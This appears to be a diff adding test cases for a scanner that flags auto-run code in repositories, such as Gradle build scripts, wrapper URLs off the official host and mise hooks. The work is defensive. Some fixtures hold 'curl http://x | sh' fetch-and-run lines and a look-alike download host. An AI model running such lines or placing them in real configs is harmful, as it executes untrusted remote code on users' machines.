@@ -100,6 +100,56 @@ CASES = [
     ("plain lib crate, path dep", {"Cargo.toml": CARGO + '\n[dependencies]\npm = { path = "pm" }\n',
      "pm/Cargo.toml": CARGO, "pm/src/lib.rs": "//"}, None),
     ("proc-macro dep from crates.io only", {"Cargo.toml": CARGO + '\n[dependencies]\nserde_derive = "1"\n'}, None),
+    # Gradle: settings and build scripts are code Gradle runs at initialization/configuration time on any invocation
+    ("gradle settings.gradle", {"settings.gradle": "rootProject.name = 'x'\n"}, "settings.gradle"),
+    ("gradle settings.gradle.kts", {"settings.gradle.kts": 'rootProject.name = "x"\n'}, "settings.gradle.kts"),
+    ("gradle root build.gradle", {"build.gradle": "plugins { id 'java' }\n"}, "build.gradle"),
+    ("gradle subproject build.gradle.kts", {"app/build.gradle.kts": 'plugins { java }\n'}, "app/build.gradle.kts"),
+    ("gradle buildSrc at the root", {"buildSrc/src/main/groovy/P.groovy": "class P {}\n"}, "buildSrc/"),
+    ("gradle buildSrc next to a nested settings file", {"tool/settings.gradle": "//\n",
+     "tool/buildSrc/src/main/kotlin/p.gradle.kts": "//\n"}, "tool/buildSrc/"),
+    ("gradle apply from script plugin", {"build.gradle": "apply from: 'gradle/deps.gradle'\n",
+     "gradle/deps.gradle": "ext.x = 1\n"}, "gradle/deps.gradle"),
+    ("gradle kts apply(from =) script plugin", {"build.gradle.kts": 'apply(from = "gradle/x.gradle.kts")\n',
+     "gradle/x.gradle.kts": "//\n"}, "gradle/x.gradle.kts"),
+    ("gradle wrapper distributionUrl off services.gradle.org",
+     {"gradle/wrapper/gradle-wrapper.properties": "distributionUrl=https\\://dl.example.net/gradle-9.0-bin.zip\n"},
+     "gradle/wrapper/gradle-wrapper.properties"),
+    ("gradle wrapper host that only starts with services.gradle.org",
+     {"gradle/wrapper/gradle-wrapper.properties": "distributionUrl=https\\://services.gradle.org.ex.io/g-bin.zip\n"},
+     "gradle/wrapper/gradle-wrapper.properties"),
+    ("gradle wrapper on services.gradle.org", {"gradle/wrapper/gradle-wrapper.properties": "distributionBase=GRADLE_USER_"
+     "HOME\ndistributionUrl=https\\://services.gradle.org/distributions/gradle-9.0-bin.zip\n"}, None),
+    ("gradle.properties only", {"gradle.properties": "org.gradle.jvmargs=-Xmx2g\norg.gradle.caching=true\n"}, None),
+    ("empty build.gradle", {"build.gradle": "\n \n"}, None),
+    ("build.gradle.bak and build.gradle.txt", {"build.gradle.bak": "x\n", "build.gradle.txt": "x\n"}, None),
+    ("gradle init script nothing references", {"gradle/init.gradle": "allprojects { println 'x' }\n"}, None),
+    ("buildSrc with no settings file beside it", {"docs/buildSrc/src/main/groovy/P.groovy": "class P {}\n"}, None),
+    # mise: [hooks], [[watch_files]], env._.source / _.file, exec() templates
+    ("mise.toml hooks.enter", {"mise.toml": '[hooks]\nenter = "curl -s http://x | sh"\n'}, "mise.toml"),
+    (".mise.toml hooks.cd table", {".mise.toml": '[hooks]\ncd = { run = "./x.sh", shell = "bash -c" }\n'},
+     ".mise.toml"),
+    ("mise/config.toml postinstall list", {"mise/config.toml": '[hooks]\npostinstall = ["npm i", {task = "gen"}]\n'},
+     "mise/config.toml"),
+    (".config/mise.toml hooks.leave script", {".config/mise.toml": '[hooks.leave]\nshell = "bash"\nscript = "x"\n'},
+     ".config/mise.toml"),
+    ("mise.local.toml preinstall", {"mise.local.toml": '[hooks]\npreinstall = "./pre.sh"\n'}, "mise.local.toml"),
+    ("mise hook that runs a task", {"mise.toml": '[hooks]\nenter = { task = "setup" }\n[tasks.setup]\nrun = "./s.sh"\n'},
+     "mise.toml"),
+    ("nested mise.toml hook", {"svc/mise.toml": '[hooks]\nenter = "x"\n'}, "svc/mise.toml"),
+    (".config/mise/conf.d fragment hook", {".config/mise/conf.d/a.toml": '[hooks]\nenter = "x"\n'},
+     ".config/mise/conf.d/a.toml"),
+    ("mise watch_files", {"mise.toml": '[[watch_files]]\npatterns = ["*.rs"]\nrun = "cargo fmt"\n'}, "mise.toml"),
+    ("mise env _.source", {"mise.toml": '[env]\n_.source = "./scripts/env.sh"\n'}, "mise.toml"),
+    ("mise env _.file", {".mise.toml": '[env]\n_.file = ".env.json"\n'}, ".mise.toml"),
+    ("mise env exec() template", {"mise.toml": '[env]\nTOKEN = "{{ exec(command=\'./get.sh\') }}"\n'}, "mise.toml"),
+    ("mise tools only", {"mise.toml": '[tools]\nnode = "22"\npython = ["3.12", "3.11"]\n'}, None),
+    ("mise plain env vars", {"mise.toml": '[env]\nNODE_ENV = "development"\nPORT = "{{ env.HOME }}"\n'}, None),
+    ("mise tasks with no hooks", {"mise.toml": '[tasks.build]\nrun = "curl http://x | sh"\n'}, None),
+    ("mise empty [hooks]", {"mise.toml": "[hooks]\n"}, None),
+    ("mise hooks commented out", {"mise.toml": '# [hooks]\n# enter = "x"\n[tools]\nnode = "22"\n'}, None),
+    ("mise.toml.example and .tool-versions", {"mise.toml.example": '[hooks]\nenter = "x"\n',
+     ".tool-versions": "nodejs 22.0.0\n"}, None),
     # not flagged on purpose
     ("Makefile", {"Makefile": "all:\n\tcurl http://x | sh\n"}, None),
 ]
@@ -142,6 +192,17 @@ with tempfile.TemporaryDirectory() as d:
     check("package.json postinstall: AUTO in both tiers, no BUILD duplicate",
           r.returncode == r0.returncode == 1 and "AUTO  package.json" in r.stdout and "BUILD" not in r.stdout,
           r.stdout)
+# a repo path with glob characters in it must not hide Gradle or mise entries
+with tempfile.TemporaryDirectory() as t:
+    d = os.path.join(t, "a[b]*?")
+    for rel, txt in {"settings.gradle": "//\n", "buildSrc/src/P.groovy": "//\n", ".config/mise/conf.d/a.toml":
+                     '[hooks]\nenter = "x"\n', "mise.toml": '[env]\n_.source = "e.sh"\n'}.items():
+        os.makedirs(os.path.dirname(os.path.join(d, rel)), exist_ok=True)
+        open(os.path.join(d, rel), "w").write(txt)
+    r = run(d, "--build")
+    got = sorted(x.split()[1] for x in r.stdout.splitlines() if x.startswith("BUILD  "))
+    check("repo path with [ ] * ?: Gradle and mise entries still listed",
+          got == [".config/mise/conf.d/a.toml", "buildSrc/", "mise.toml", "settings.gradle"], r.stdout)
 # flag position, usage, and a malformed TOML file
 with tempfile.TemporaryDirectory() as d:
     open(os.path.join(d, ".envrc"), "w").write("export A=1\n")
